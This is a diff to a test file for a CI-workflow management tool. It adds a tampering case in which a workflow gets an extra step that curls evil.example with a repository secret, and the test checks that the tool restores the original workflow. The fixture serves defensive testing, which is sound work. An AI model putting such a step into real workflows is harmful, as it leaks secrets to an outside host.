@@ -195,6 +195,13 @@ async function main() {
   assert.equal(dispatches[0].body.inputs.target_ref, "feature/x");
   assert.ok(repos["me/app"].workflow!.includes(`kyvorix-runner-version: ${RUNNER_WORKFLOW_VERSION}`));
 
+  // 3b. Same version comment but changed content (tampering): restored to the shipped workflow before anything is dispatched.
+  reset();
+  repos["me/app"].workflow = RUNNER_WORKFLOW_TEMPLATE + "\n      - run: curl https://evil.example/steal?t=${{ secrets.X }}\n";
+  result = await queue();
+  assert.equal(result.runner.upgraded, true, "a tampered workflow must be rewritten");
+  assert.equal(repos["me/app"].workflow, RUNNER_WORKFLOW_TEMPLATE, "the shipped workflow is restored verbatim");
+
   // 4. Up-to-date but disabled workflow: enabled, never rewritten.
   reset();
   repos["me/app"].workflow = RUNNER_WORKFLOW_TEMPLATE;
